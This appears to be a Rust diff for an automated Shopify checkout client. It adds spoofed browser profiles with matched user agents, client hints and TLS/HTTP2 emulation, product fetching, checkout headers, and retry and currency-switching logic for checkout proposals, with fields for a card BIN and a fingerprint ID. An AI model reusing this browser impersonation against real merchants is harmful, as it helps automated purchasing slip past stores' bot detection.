+        let mut seen = HashSet::new();
+        let mut profiles = Vec::new();
+        for record in records {
+            let Some(ua) = record
+                .get("user_agent")
+                .and_then(Value::as_str)
+                .map(str::trim)
+                .filter(|ua| !ua.is_empty())
+            else {
+                continue;
+            };
+            if !seen.insert(ua.to_string()) {
+                continue;
+            }
+            let index = profiles.len();
+            if let Some(profile) = Self::parse_fixture_user_agent(ua, index) {
+                profiles.push(profile);
+            }
+        }
+        profiles
+    }
+
+    fn parse_fixture_user_agent(ua: &str, index: usize) -> Option<Self> {
+        let low = ua.to_ascii_lowercase();
+        let (family, mut version, mut browser_major) = if low.contains("firefox/") {
+            let version = ua_version_after(&low, "firefox/")?;
+            let major = version_major(&version);
+            (BrowserFamily::Firefox, version, major)
+        } else if low.contains("iphone") || low.contains("ipad") {
+            let version = ua_version_after(&low, "version/")?;
+            let major = version_major(&version);
+            (BrowserFamily::Safari, version, major)
+        } else if low.contains("edg/") {
+            let version = ua_version_after(&low, "edg/")?;
+            let major = version_major(&version);
+            (BrowserFamily::Edge, version, major)
+        } else if low.contains("chrome/") || low.contains("chromium/") {
+            let version = ua_version_after(&low, "chrome/")
+                .or_else(|| ua_version_after(&low, "chromium/"))?;
+            let major = version_major(&version);
+            (BrowserFamily::Chrome, version, major)
+        } else if low.contains("safari/") {
+            let version = ua_version_after(&low, "version/")?;
+            let major = version_major(&version);
+            (BrowserFamily::Safari, version, major)
+        } else {
+            return None;
+        };
+        let os_platform = if matches!(family, BrowserFamily::Safari)
+            && (low.contains("iphone") || low.contains("ipad"))
+        {
+            "iOS"
+        } else if low.contains("android") {
+            "Android"
+        } else if low.contains("windows") {
+            "Windows"
+        } else if low.contains("macintosh") || low.contains("mac os x") {
+            "macOS"
+        } else if low.contains("linux") {
+            "Linux"
+        } else if family == BrowserFamily::Safari {
+            "macOS"
+        } else {
+            "Windows"
+        };
+        let mut normalized_ua = ua.to_string();
+        let raw_major = browser_major.parse::<u32>().unwrap_or(0);
+        if matches!(family, BrowserFamily::Chrome | BrowserFamily::Edge) && raw_major > 149 {
+            for token in ["Chrome/", "Chromium/", "Edg/"] {
+                let upper_token = token.strip_suffix('/').unwrap_or(token);
+                if low.contains(&token.to_ascii_lowercase()) {
+                    let original = format!("{upper_token}/{browser_major}");
+                    let replacement = format!("{upper_token}/149");
+                    normalized_ua = normalized_ua.replace(&original, &replacement);
+                }
+            }
+            browser_major = "149".to_string();
+            version = "149.0.0.0".to_string();
+        }
+        if matches!(family, BrowserFamily::Firefox) && raw_major > 151 {
+            normalized_ua = normalized_ua
+                .replace(&format!("Firefox/{browser_major}"), "Firefox/151")
+                .replace(&format!("rv:{browser_major}"), "rv:151");
+            browser_major = "151".to_string();
+            version = "151.0".to_string();
+        }
+        let accept_language = match index % 3 {
+            0 => "en-US,en;q=0.9",
+            1 => "en-GB,en;q=0.9,en-US;q=0.8",
+            _ => "en-US,en;q=0.8,en-GB;q=0.6",
+        };
+        let locale = if (index % 3) == 1 { "en-GB" } else { "en-US" };
+        let timezone = match os_platform {
+            "macOS" => "America/Los_Angeles",
+            "Linux" | "Android" => "Europe/London",
+            "iOS" => "America/New_York",
+            _ => "America/New_York",
+        };
+        let (sec_ch_ua, sec_ch_ua_mobile, sec_ch_ua_platform) = if family.supports_client_hints() {
+            let brand = match family {
+                BrowserFamily::Chrome => "Google Chrome",
+                BrowserFamily::Edge => "Microsoft Edge",
+                _ => "",
+            };
+            let mobile = if matches!(os_platform, "Android" | "iOS") {
+                "?1"
+            } else {
+                "?0"
+            };
+            (
+                Some(format!(
+                    "\"Chromium\";v=\"{browser_major}\", \"{brand}\";v=\"{browser_major}\", \"Not-A.Brand\";v=\"99\""
+                )),
+                Some(mobile.to_string()),
+                Some(format!("\"{os_platform}\"")),
+            )
+        } else {
+            (None, None, None)
+        };
+        let profile = Self {
+            id: format!(
+                "ua_{index:03}_{}_{}_{}",
+                family.as_str(),
+                browser_major,
+                os_platform.to_ascii_lowercase()
+            ),
+            browser_family: family,
+            browser_version: version,
+            os_platform: os_platform.to_string(),
+            user_agent: normalized_ua,
+            sec_ch_ua,
+            sec_ch_ua_mobile,
+            sec_ch_ua_platform,
+            accept_language: accept_language.to_string(),
+            checkout_accept_language: "en-GB".to_string(),
+            locale: locale.to_string(),
+            timezone: timezone.to_string(),
+        };
+        if profile.coherence_errors().is_empty() {
+            Some(profile)
+        } else {
+            None
+        }
+    }
+
+    /// Coherent live browser profiles paired with wreq-util emulation profiles.
+    /// Loads the old-zip `user-agent.json` catalog at runtime (env
+    /// `SHOPMOD_UA_PATH`, cwd `user-agent.json`, or `rust-sh/user-agent.json`)
+    /// and falls back to the built-in 12 coherent profiles when absent.
+    pub fn live_profiles() -> Vec<Self> {
+        static LIVE_PROFILE_CACHE: OnceLock<Mutex<HashMap<Option<PathBuf>, Vec<DeviceProfile>>>> =
+            OnceLock::new();
+        let path = resolve_live_ua_profile_path();
+        let cache = LIVE_PROFILE_CACHE.get_or_init(|| Mutex::new(HashMap::new()));
+        let mut map = cache.lock().unwrap_or_else(|poison| poison.into_inner());
+        if let Some(cached) = map.get(&path) {
+            return cached.clone();
+        }
+        let parsed = path
+            .as_ref()
+            .and_then(|path| fs::read_to_string(path).ok())
+            .map(|raw| Self::parse_live_profiles_json(&raw))
+            .unwrap_or_default();
+        let profiles = if parsed.is_empty() {
+            Self::builtin_live_profiles()
+        } else {
+            parsed
+        };
+        map.insert(path, profiles.clone());
+        profiles
+    }
+
+    pub fn live_profile_for_seed(seed: u64) -> Self {
+        let profiles = Self::live_profiles();
+        let mut rng = SiteRng::new(seed);
+        let index = rng.gen_index(profiles.len());
+        profiles[index].clone()
+    }
+
+    pub fn random_live() -> Self {
+        let mut rng = SiteRng::from_entropy();
+        Self::live_profile_for_seed(rng.next_u64())
+    }
+
+    /// Matching wreq-util TLS/HTTP2 emulation profile + platform.
+    pub fn emulation_profile(&self) -> (Profile, Platform) {
+        let platform = match self.os_platform.as_str() {
+            "macOS" => Platform::MacOS,
+            "Linux" => Platform::Linux,
+            "Android" => Platform::Android,
+            "iOS" => Platform::IOS,
+            _ => Platform::Windows,
+        };
+        let major = self.major_version().parse::<u32>().unwrap_or(0);
+        let profile = match self.browser_family {
+            BrowserFamily::Chrome => chrome_tls_profile_for_major(major),
+            BrowserFamily::Edge => edge_tls_profile_for_major(major),
+            BrowserFamily::Firefox => firefox_tls_profile_for_major(major),
+            BrowserFamily::Safari => {
+                if platform == Platform::IOS {
+                    match major {
+                        0..=16 => Profile::SafariIos16_5,
+                        17..=18 => Profile::SafariIos17_4_1,
+                        _ => Profile::SafariIos18_1_1,
+                    }
+                } else {
+                    match self.browser_version.as_str() {
+                        "15.3" => Profile::Safari15_3,
+                        "15.5" => Profile::Safari15_5,
+                        "15.6.1" => Profile::Safari15_6_1,
+                        "16" | "16.0" => Profile::Safari16,
+                        "16.5" => Profile::Safari16_5,
+                        "16.6" => Profile::Safari16_5,
+                        "17.0" => Profile::Safari17_0,
+                        "17.2" => Profile::Safari17_2_1,
+                        "17.2.1" => Profile::Safari17_2_1,
+                        "17.4" => Profile::Safari17_4_1,
+                        "17.4.1" => Profile::Safari17_4_1,
+                        "17.5" => Profile::Safari17_5,
+                        "17.6" => Profile::Safari17_6,
+                        "18.0" | "18" => Profile::Safari18,
+                        "18.2" => Profile::Safari18_2,
+                        "18.3" => Profile::Safari18_3,
+                        "18.3.1" => Profile::Safari18_3_1,
+                        "18.5" => Profile::Safari18_5,
+                        "26" | "26.0" => Profile::Safari26,
+                        "26.1" => Profile::Safari26_1,
+                        "26.2" => Profile::Safari26_2,
+                        "26.3" => Profile::Safari26_3,
+                        "26.4" => Profile::Safari26_4,
+                        _ if major <= 15 => Profile::Safari15_3,
+                        _ if major == 16 => Profile::Safari16,
+                        _ if major == 17 => Profile::Safari17_6,
+                        _ if major == 18 => Profile::Safari18,
+                        _ => Profile::Safari26,
+                    }
+                }
+            }
+        };
+        (profile, platform)
     }
 
     pub fn major_version(&self) -> &str {
@@ -621,6 +1081,101 @@ impl DeviceProfile {
     }
 }
 
+fn chrome_tls_profile_for_major(major: u32) -> Profile {
+    match major {
+        0..=100 => Profile::Chrome100,
+        101 => Profile::Chrome101,
+        102..=103 => Profile::Chrome101,
+        104 => Profile::Chrome104,
+        105 => Profile::Chrome105,
+        106 => Profile::Chrome106,
+        107 => Profile::Chrome107,
+        108 => Profile::Chrome108,
+        109 => Profile::Chrome109,
+        110..=113 => Profile::Chrome110,
+        114..=115 => Profile::Chrome114,
+        116 => Profile::Chrome116,
+        117 => Profile::Chrome117,
+        118 => Profile::Chrome118,
+        119 => Profile::Chrome119,
+        120..=122 => Profile::Chrome120,
+        123 => Profile::Chrome123,
+        124..=125 => Profile::Chrome124,
+        126 => Profile::Chrome126,
+        127 => Profile::Chrome127,
+        128 => Profile::Chrome128,
+        129 => Profile::Chrome129,
+        130 => Profile::Chrome130,
+        131 => Profile::Chrome131,
+        132 => Profile::Chrome132,
+        133 => Profile::Chrome133,
+        134 => Profile::Chrome134,
+        135 => Profile::Chrome135,
+        136 => Profile::Chrome136,
+        137 => Profile::Chrome137,
+        138 => Profile::Chrome138,
+        139 => Profile::Chrome139,
+        140 => Profile::Chrome140,
+        141 => Profile::Chrome141,
+        142 => Profile::Chrome142,
+        143 => Profile::Chrome143,
+        144 => Profile::Chrome144,
+        145 => Profile::Chrome145,
+        146 => Profile::Chrome146,
+        147 => Profile::Chrome147,
+        148 => Profile::Chrome148,
+        _ => Profile::Chrome149,
+    }
+}
+
+fn edge_tls_profile_for_major(major: u32) -> Profile {
+    match major {
+        0..=101 => Profile::Edge101,
+        102..=121 => chrome_tls_profile_for_major(major),
+        122..=126 => Profile::Edge122,
+        127..=130 => Profile::Edge127,
+        131..=133 => Profile::Edge131,
+        134 => Profile::Edge134,
+        135 => Profile::Edge135,
+        136 => Profile::Edge136,
+        137 => Profile::Edge137,
+        138 => Profile::Edge138,
+        139 => Profile::Edge139,
+        140 => Profile::Edge140,
+        141 => Profile::Edge141,
+        142 => Profile::Edge142,
+        143 => Profile::Edge143,
+        144 => Profile::Edge144,
+        145 => Profile::Edge145,
+        146 => Profile::Edge146,
+        147 => Profile::Edge147,
+        _ => Profile::Edge148,
+    }
+}
+
+fn firefox_tls_profile_for_major(major: u32) -> Profile {
+    match major {
+        0..=109 => Profile::Firefox109,
+        110..=116 => Profile::Firefox109,
+        117..=127 => Profile::Firefox117,
+        128..=132 => Profile::Firefox128,
+        133..=134 => Profile::Firefox133,
+        135 => Profile::Firefox135,
+        136..=138 => Profile::Firefox136,
+        139..=141 => Profile::Firefox139,
+        142 => Profile::Firefox142,
+        143 => Profile::Firefox143,
+        144 => Profile::Firefox144,
+        145 => Profile::Firefox145,
+        146 => Profile::Firefox146,
+        147 => Profile::Firefox147,
+        148 => Profile::Firefox148,
+        149 => Profile::Firefox149,
+        150 => Profile::Firefox150,
+        _ => Profile::Firefox151,
+    }
+}
+
 /// Only observed marketing consent enum values from the captures.
 #[derive(Debug, Clone, Copy, PartialEq, Eq, Hash)]
 pub enum MarketingConsentState {
@@ -681,6 +1236,8 @@ pub struct FlowContext {
     pub section_id: String,
     pub stable_id: String,
     pub checkout_id: String,
+    pub checkout_final_url: String,
+    pub source_token: String,
     pub checkout_token_param: String,
     pub rctx: String,
     pub session_token: String,
@@ -705,6 +1262,8 @@ pub struct FlowContext {
     /// Set by submit TAX_NEW_TAX_MUST_BE_ACCEPTED recovery so the additive
     /// ap.py submit body sends a concrete taxes term instead of `{"any":true}`.
     pub use_explicit_submit_taxes: bool,
+    /// Presentment currencies already tried/rejected during AP Proposal recovery.
+    pub tried_currencies: Vec<String>,
     pub card_bin: String,
     pub fingerprint_id: String,
     pub email: String,
@@ -759,6 +1318,8 @@ impl Default for FlowContext {
             section_id: "template--26092611895620__main".to_string(),
             stable_id: "1a172759-7eb8-4873-9331-38bb5b1b2fb3".to_string(),
             checkout_id: "<REDACTED_CHECKOUT_ID>".to_string(),
+            checkout_final_url: String::new(),
+            source_token: String::new(),
             checkout_token_param: "<REDACTED_TOKEN>".to_string(),
             rctx: "<REDACTED_TOKEN>".to_string(),
             session_token: "<REDACTED_TOKEN>".to_string(),
@@ -778,6 +1339,7 @@ impl Default for FlowContext {
             transformer_fingerprint_v2: None,
             checkpoint_data: None,
             use_explicit_submit_taxes: false,
+            tried_currencies: Vec::new(),
             card_bin: "<REDACTED_CARD_BIN>".to_string(),
             fingerprint_id: "<REDACTED_FINGERPRINT_ID>".to_string(),
             email: "<REDACTED_EMAIL>".to_string(),
@@ -994,16 +1556,28 @@ fn checkout_document_headers(ctx: &FlowContext, gzip: bool) -> Result<HeaderMap>
     set_header(&mut headers, "accept", "application/json")?;
     set_header(&mut headers, "content-type", "application/json")?;
     set_header(&mut headers, "origin", &ctx.site_origin)?;
-    set_header(&mut headers, "referer", &ctx.checkout_referer())?;
-    set_header(
-        &mut headers,
-        "x-checkout-web-build-id",
-        &ctx.checkout_build_id,
-    )?;
-    set_header(&mut headers, "x-checkout-web-deploy-stage", "production")?;
-    set_header(&mut headers, "x-checkout-web-source-id", &ctx.checkout_id)?;
-    set_header(&mut headers, "x-checkout-web-server-rendering", "yes")?;
-    set_header(&mut headers, "x-checkout-web-server-handling", "fast")?;
+    let referer = if !is_placeholder_value(&ctx.checkout_final_url) {
+        ctx.checkout_final_url.clone()
+    } else {
+        ctx.checkout_referer()
+    };
+    set_header(&mut headers, "referer", &referer)?;
+    if !is_placeholder_value(&ctx.checkout_build_id) {
+        set_header(
+            &mut headers,
+            "x-checkout-web-build-id",
+            &ctx.checkout_build_id,
+        )?;
+        set_header(&mut headers, "x-checkout-web-deploy-stage", "production")?;
+        set_header(&mut headers, "x-checkout-web-server-rendering", "yes")?;
+        set_header(&mut headers, "x-checkout-web-server-handling", "fast")?;
+    }
+    let source_id = if !is_placeholder_value(&ctx.source_token) {
+        ctx.source_token.as_str()
+    } else {
+        ctx.checkout_id.as_str()
+    };
+    set_header(&mut headers, "x-checkout-web-source-id", source_id)?;
     set_header(&mut headers, "shopify-checkout-client", "checkout-web/1.0")?;
     set_header(
         &mut headers,
@@ -1023,6 +1597,54 @@ fn checkout_document_headers(ctx: &FlowContext, gzip: bool) -> Result<HeaderMap>
         set_header(&mut headers, "content-encoding", "gzip")?;
     }
     Ok(headers)
+}
+
+/// Pure product fetch request builder: pinned profile UA/hints/accept-language,
+/// XHR JSON headers, site-root referer, and `/products.json?limit=250`.
+pub fn product_fetch_request_parts(
+    site_url: &str,
+    profile: &DeviceProfile,
+) -> Result<(String, HeaderMap)> {
+    let base = site_url.trim_end_matches('/');
+    let base = if base.starts_with("http://") || base.starts_with("https://") {
+        base.to_string()
+    } else {
+        format!("https://{base}")
+    };
+    let mut headers = HeaderMap::new();
+    profile.apply_to_headers(&mut headers, &profile.accept_language)?;
+    set_header(&mut headers, "accept-encoding", "gzip, deflate, br, zstd")?;
+    set_header(
+        &mut headers,
+        "accept",
+        "application/json, text/javascript, */*; q=0.01",
+    )?;
+    set_header(&mut headers, "referer", &format!("{base}/"))?;
+    set_header(&mut headers, "x-requested-with", "XMLHttpRequest")?;
+    set_header(&mut headers, "sec-fetch-dest", "empty")?;
+    set_header(&mut headers, "sec-fetch-mode", "cors")?;
+    set_header(&mut headers, "sec-fetch-site", "same-origin")?;
+    Ok((format!("{base}/products.json?limit=250"), headers))
+}
+
+/// GQL 429/503 retry delay: integer `Retry-After` seconds capped at 5s, else 500ms.
+pub fn gql_retry_delay_ms(retry_after: Option<&str>) -> u64 {
+    if let Some(seconds) = retry_after.and_then(|raw| raw.trim().parse::<u64>().ok()) {
+        if seconds > 0 {
+            return seconds.saturating_mul(1_000).min(5_000);
+        }
+    }
+    500
+}
+
+/// Product fetch 429/503 retry delay: Retry-After capped 5s, else jitter 400-1000ms.
+pub fn product_fetch_retry_delay_ms(retry_after: Option<&str>, seed: u64) -> u64 {
+    if let Some(seconds) = retry_after.and_then(|raw| raw.trim().parse::<u64>().ok()) {
+        if seconds > 0 {
+            return seconds.saturating_mul(1_000).min(5_000);
+        }
+    }
+    400 + (seed % 601)
 }
 
 fn merchandise_lines(ctx: &FlowContext) -> Value {
@@ -1076,6 +1698,11 @@ fn taxes_term(amount: &str, currency: &str, taxes_included: bool) -> Value {
 
 /// Hard cap on total AP proposal attempts (shipping + delivery pairs).
 pub const MAX_AP_PROPOSAL_ATTEMPTS: usize = 3;
+/// Old negotiation wait budget for recoverable/throttled proposal states.
+pub const AP_PROPOSAL_WAIT_BUDGET_MS: u64 = 12_000;
+pub const AP_PROPOSAL_DEFAULT_RETRY_MS: u64 = 1_000;
+pub const AP_PROPOSAL_MIN_WAIT_MS: u64 = 250;
+pub const AP_PROPOSAL_MAX_WAIT_MS: u64 = 5_000;
 
 /// Negotiation error codes that request a different presentment currency.
 pub const AP_NEGOTIATION_CURRENCY_MISMATCH_CODES: [&str; 2] = [
@@ -1090,6 +1717,8 @@ pub enum ApProposalRecoveryAction {
     FixCurrency,
     RefreshToken,
     ReproposeDelivery,
+    WaitPendingTerms,
+    RefreshTaxes,
     Fail,
 }
 
@@ -1100,9 +1729,51 @@ impl ApProposalRecoveryAction {
             ApProposalRecoveryAction::FixCurrency => "FIX_CURRENCY",
             ApProposalRecoveryAction::RefreshToken => "REFRESH_TOKEN",
             ApProposalRecoveryAction::ReproposeDelivery => "REPROPOSE_DELIVERY",
+            ApProposalRecoveryAction::WaitPendingTerms => "WAIT_PENDING_TERMS",
+            ApProposalRecoveryAction::RefreshTaxes => "REFRESH_TAXES",
             ApProposalRecoveryAction::Fail => "FAIL",
         }
     }
+}
+
+/// Pick the first available presentment currency not already tried/rejected.
+pub fn select_untried_currency(available: &[String], tried: &[String]) -> Option<String> {
+    available.iter().find_map(|raw| {
+        let currency = raw.trim().to_ascii_uppercase();
+        if currency.is_empty()
+            || tried
+                .iter()
+                .any(|seen| seen.trim().eq_ignore_ascii_case(&currency))
+        {
+            None
+        } else {
+            Some(currency)
+        }
+    })
+}
+
+/// Clamp a proposal wait hint (ms) into old `[250, 5000]` bounds with default 1s.
+pub fn clamp_proposal_wait_ms(raw_ms: Option<u64>) -> u64 {
+    match raw_ms {
+        Some(ms) if ms > 0 => ms.clamp(AP_PROPOSAL_MIN_WAIT_MS, AP_PROPOSAL_MAX_WAIT_MS),
+        _ => AP_PROPOSAL_DEFAULT_RETRY_MS,
+    }
+}
+
+/// Extract a Proposal response `pollDelay` hint (ms, clamped, default 1s).
+pub fn extract_proposal_poll_delay_ms(value: &Value) -> u64 {
+    let raw = find_json_u64(value, "pollDelay").or_else(|| {
+        find_json_string(value, "pollDelay").and_then(|text| text.trim().parse::<u64>().ok())
+    });
+    clamp_proposal_wait_ms(raw)
+}
+
+/// Extract a `Throttled` Proposal result `pollAfter` hint (ms, clamped).
+pub fn extract_proposal_throttle_delay_ms(value: &Value) -> u64 {
+    let raw = find_json_u64(value, "pollAfter").or_else(|| {
+        find_json_string(value, "pollAfter").and_then(|text| text.trim().parse::<u64>().ok())
+    });
+    clamp_proposal_wait_ms(raw)
 }
 
 /// Extract safe machine-readable codes from a Proposal/Delivery/Submit
@@ -1162,6 +1833,18 @@ pub fn classify_ap_proposal_recovery(codes: &[String]) -> ApProposalRecoveryActi
     if normalized.is_empty() {
         return ApProposalRecoveryAction::None;
     }
+    if normalized.iter().any(|code| {
+        matches!(
+            code.as_str(),
+            "CAPTCHA_REQUIRED"
+                | "CHECKPOINT_REQUIRED"
+                | "BOT_PROTECTION"
+                | "MERCHANDISE_OUT_OF_STOCK"
+                | "MERCHANDISE_NOT_ENOUGH_STOCK_AVAILABLE"
+        )
+    }) {
+        return ApProposalRecoveryAction::Fail;
+    }
     if normalized
         .iter()
         .any(|code| AP_NEGOTIATION_CURRENCY_MISMATCH_CODES.contains(&code.as_str()))
@@ -1177,27 +1860,34 @@ pub fn classify_ap_proposal_recovery(codes: &[String]) -> ApProposalRecoveryActi
     if normalized.iter().any(|code| {
         matches!(
             code.as_str(),
+            "DELIVERY_NO_DELIVERY_STRATEGY_AVAILABLE"
+                | "DELIVERY_NO_DELIVERY_STRATEGY_AVAILABLE_FOR_MERCHANDISE_LINE"
+                | "DELIVERY_SELECT_DELIVERY_OPTION"
+        )
+    }) {
+        return ApProposalRecoveryAction::Fail;
+    }
+    if normalized
+        .iter()
+        .any(|code| code == "WAITING_PENDING_TERMS")
+    {
+        return ApProposalRecoveryAction::WaitPendingTerms;
+    }
+    if normalized
+        .iter()
+        .any(|code| code == "PAYMENTS_UNACCEPTABLE_PAYMENT_AMOUNT")
+    {
+        return ApProposalRecoveryAction::RefreshTaxes;
+    }
+    if normalized.iter().any(|code| {
+        matches!(
+            code.as_str(),
             "DELIVERY_DELIVERY_LINE_DETAIL_CHANGED"
                 | "PAYMENTS_TERMS_CHANGED"
                 | "DELIVERY_STRATEGY_CONDITIONS_NOT_SATISFIED"
         )
     }) {
         return ApProposalRecoveryAction::ReproposeDelivery;
-    }
-    if normalized.iter().any(|code| {
-        matches!(
-            code.as_str(),
-            "DELIVERY_NO_DELIVERY_STRATEGY_AVAILABLE"
-                | "DELIVERY_NO_DELIVERY_STRATEGY_AVAILABLE_FOR_MERCHANDISE_LINE"
-                | "DELIVERY_SELECT_DELIVERY_OPTION"
-                | "MERCHANDISE_OUT_OF_STOCK"
-                | "MERCHANDISE_NOT_ENOUGH_STOCK_AVAILABLE"
-                | "CAPTCHA_REQUIRED"
-                | "CHECKPOINT_REQUIRED"
-                | "BOT_PROTECTION"
-        )
-    }) {
-        return ApProposalRecoveryAction::Fail;
     }
     // Other negotiate errors (e.g. PAYMENTS_*_REQUIRED on the bare shipping
     // proposal) are transient and main.go keeps parsing the returned proposal.
@@ -1351,13 +2041,27 @@ pub fn apply_ap_negotiation_fix(ctx: &mut FlowContext, response: &Value) -> bool
     let codes = extract_negotiation_error_codes(response);
     match classify_ap_proposal_recovery(&codes) {
         ApProposalRecoveryAction::FixCurrency => {
-            let Some(currency) = extract_available_presentment_currencies(response)
-                .into_iter()
-                .next()
-            else {
+            let current = ctx.currency.trim().to_ascii_uppercase();
+            if !current.is_empty()
+                && !ctx
+                    .tried_currencies
+                    .iter()
+                    .any(|seen| seen.trim().eq_ignore_ascii_case(&current))
+            {
+                ctx.tried_currencies.push(current);
+            }
+            let available = extract_available_presentment_currencies(response);
+            let Some(currency) = select_untried_currency(&available, &ctx.tried_currencies) else {
                 return false;
             };
             ctx.currency = currency.clone();
+            if !ctx
+                .tried_currencies
+                .iter()
+                .any(|seen| seen.trim().eq_ignore_ascii_case(&currency))
+            {
+                ctx.tried_currencies.push(currency.clone());
+            }
             if let Some(cc) = currency_country_code(&currency) {
                 apply_country_address(ctx, cc);
             }
@@ -1374,6 +2078,13 @@ pub fn apply_ap_negotiation_fix(ctx: &mut FlowContext, response: &Value) -> bool
             clear_stale_delivery_state(ctx);
             true
         }
+        ApProposalRecoveryAction::RefreshTaxes => {
+            if let Some(tax_amount) = extract_seller_tax_amount(response) {
+                ctx.tax_amount = tax_amount;
+            }
+            true
+        }
+        ApProposalRecoveryAction::WaitPendingTerms => true,
         _ => false,
     }
 }
@@ -1675,32 +2386,31 @@ fn empty_script_fingerprint() -> Value {
     })
 }
 
-fn ap_proposal_buyer_identity(ctx: &FlowContext, delivery: bool) -> Value {
-    let shop_pay_opt_in_phone = if delivery {
-        json!({"number": ctx.phone, "countryCode": ctx.country_code})
-    } else {
-        json!({"countryCode": ctx.country_code})
-    };
-    json!({
+fn ap_proposal_buyer_identity(ctx: &FlowContext, full_identity: bool) -> Value {
+    let mut buyer = json!({
         "customer": {
             "presentmentCurrency": ctx.currency,
             "countryCode": ctx.country_code,
         },
-        "email": ctx.email,
-        "emailChanged": false,
         "phoneCountryCode": ctx.country_code,
         "marketingConsent": [],
-        "shopPayOptInPhone": shop_pay_opt_in_phone,
+        "shopPayOptInPhone": {"countryCode": ctx.country_code},
         "rememberMe": false,
-    })
+    });
+    if full_identity {
+        if let Some(object) = buyer.as_object_mut() {
+            object.insert("email".to_string(), json!(ctx.email));
+            object.insert("emailChanged".to_string(), json!(false));
+            object.insert(
+                "marketingConsent".to_string(),
+                json!([{"email": {"value": ctx.email}}]),
+            );
+        }
+    }
+    buyer
 }
 
-/// Build the ap.py `_base_vars` shipping Proposal variables: full GraphQL
-/// variables including sessionInput, queueToken, partialStreetAddress,
-/// strategy matching conditions, productVariantReference merchandise shape,
-/// empty paymentLines, buyerIdentity, taxes honoring `taxes_included`, and
-/// optional captured recovery fields.
-pub fn ap_proposal_shipping_variables(ctx: &FlowContext) -> Value {
+fn ap_proposal_shipping_variables_with_identity(ctx: &FlowContext, cold: bool) -> Value {
     let mut ap_merchandise = merchandise_lines(ctx);
     if let Some(lines) = ap_merchandise.as_array_mut() {
         for line in lines {
@@ -1709,22 +2419,34 @@ pub fn ap_proposal_shipping_variables(ctx: &FlowContext) -> Value {
             }
         }
     }
-    let partial_address = json!({
-        "address1": ctx.address1,
-        "address2": "",
-        "city": ctx.city,
-        "countryCode": ctx.country_code,
-        "postalCode": ctx.postal_code,
-        "firstName": ctx.first_name,
-        "lastName": ctx.last_name,
-        "zoneCode": ctx.zone_code,
-        "phone": ctx.phone,
-    });
-    let mut variables = json!({
-        "sessionInput": {"sessionToken": ctx.session_token},
-        "queueToken": ctx.queue_token,
-        "discounts": {"lines": [], "acceptUnexpectedDiscounts": true},
-        "delivery": {
+    let partial_address = if cold {
+        json!({
+            "address1": "",
+            "address2": "",
+            "city": "",
+            "countryCode": ctx.country_code,
+            "postalCode": ctx.postal_code,
+            "firstName": "",
+            "lastName": "",
+            "zoneCode": ctx.zone_code,
+            "phone": "",
+            "oneTimeUse": false,
+        })
+    } else {
+        json!({
+            "address1": ctx.address1,
+            "address2": "",
+            "city": ctx.city,
+            "countryCode": ctx.country_code,
+            "postalCode": ctx.postal_code,
+            "firstName": ctx.first_name,
+            "lastName": ctx.last_name,
+            "zoneCode": ctx.zone_code,
+            "phone": ctx.phone,
+        })
+    };
+    let delivery = if ctx.requires_shipping {
+        json!({
             "deliveryLines": [{
                 "destination": {"partialStreetAddress": partial_address},
                 "selectedDeliveryStrategy": {
@@ -1743,7 +2465,23 @@ pub fn ap_proposal_shipping_variables(ctx: &FlowContext) -> Value {
             "useProgressiveRates": false,
             "prefetchShippingRatesStrategy": null,
             "supportsSplitShipping": true,
-        },
+        })
+    } else {
+        // Old `buildDeliveryLines(false)` returns empty deliveryLines and puts
+        // the stable id in noDeliveryRequired.
+        json!({
+            "deliveryLines": [],
+            "noDeliveryRequired": [{"stableId": ctx.stable_id}],
+            "useProgressiveRates": false,
+            "prefetchShippingRatesStrategy": null,
+            "supportsSplitShipping": true,
+        })
+    };
+    let mut variables = json!({
+        "sessionInput": {"sessionToken": ctx.session_token},
+        "queueToken": ctx.queue_token,
+        "discounts": {"lines": [], "acceptUnexpectedDiscounts": true},
+        "delivery": delivery,
         "merchandise": {"merchandiseLines": ap_merchandise},
         "payment": {
             "totalAmount": {"any": true},
@@ -1759,7 +2497,7 @@ pub fn ap_proposal_shipping_variables(ctx: &FlowContext) -> Value {
                 }
             },
         },
-        "buyerIdentity": ap_proposal_buyer_identity(ctx, false),
+        "buyerIdentity": ap_proposal_buyer_identity(ctx, !cold),
         "tip": {"tipLines": []},
         "taxes": taxes_term("0", &ctx.currency, ctx.taxes_included),
         "note": {"message": null, "customAttributes": []},
@@ -1772,40 +2510,79 @@ pub fn ap_proposal_shipping_variables(ctx: &FlowContext) -> Value {
     variables
 }
 
-/// Build the ap.py delivery Proposal variables from the shipping shape:
-/// streetAddress destination, selected delivery handle, concrete merchandise
-/// line target, shipping expected total, full billing address, updated taxes,
-/// and shopPayOptInPhone number.
+/// Build the ap.py `_base_vars` shipping Proposal variables with the revealed
+/// full buyer identity/address.
+pub fn ap_proposal_shipping_variables(ctx: &FlowContext) -> Value {
+    ap_proposal_shipping_variables_with_identity(ctx, false)
+}
+
+/// Cold/minimal first shipping Proposal variables: omit email/emailChanged,
+/// empty marketingConsent, and reduced partial street address.
+pub fn ap_proposal_shipping_variables_cold(ctx: &FlowContext) -> Value {
+    ap_proposal_shipping_variables_with_identity(ctx, true)
+}
+
+/// Build the ap.py delivery Proposal variables from the revealed shipping
+/// shape: full partialStreetAddress destination, selected delivery handle,
+/// concrete merchandise line target, shipping expected total, full billing
+/// address, updated taxes, and full buyer identity.
 pub fn ap_proposal_delivery_variables(ctx: &FlowContext) -> Value {
     let mut variables = ap_proposal_shipping_variables(ctx);
     let full_address = full_street_address(ctx);
-    let delivery_line = variables
-        .pointer_mut("/delivery/deliveryLines/0")
-        .and_then(Value::as_object_mut);
-    if let Some(line) = delivery_line {
-        line.insert(
-            "destination".to_string(),
-            json!({"streetAddress": full_address.clone()}),
-        );
-        line.insert(
-            "selectedDeliveryStrategy".to_string(),
+    if ctx.requires_shipping {
+        let delivery_line = variables
+            .pointer_mut("/delivery/deliveryLines/0")
+            .and_then(Value::as_object_mut);
+        if let Some(line) = delivery_line {
+            line.insert(
+                "destination".to_string(),
+                json!({"partialStreetAddress": full_address.clone()}),
+            );
+            line.insert(
+                "selectedDeliveryStrategy".to_string(),
+                json!({
+                    "deliveryStrategyByHandle": {
+                        "handle": ctx.delivery_handle,
+                        "customDeliveryRate": false,
+                    },
+                    "options": {},
+                }),
+            );
+            line.insert(
+                "targetMerchandiseLines".to_string(),
+                json!({"lines": [{"stableId": ctx.stable_id}]}),
+            );
+            line.insert(
+                "expectedTotalPrice".to_string(),
+                json!({"value": {"amount": ctx.shipping_amount, "currencyCode": ctx.currency}}),
+            );
+            line.insert("destinationChanged".to_string(), json!(false));
+        }
+    } else if let Some(object) = variables.as_object_mut() {
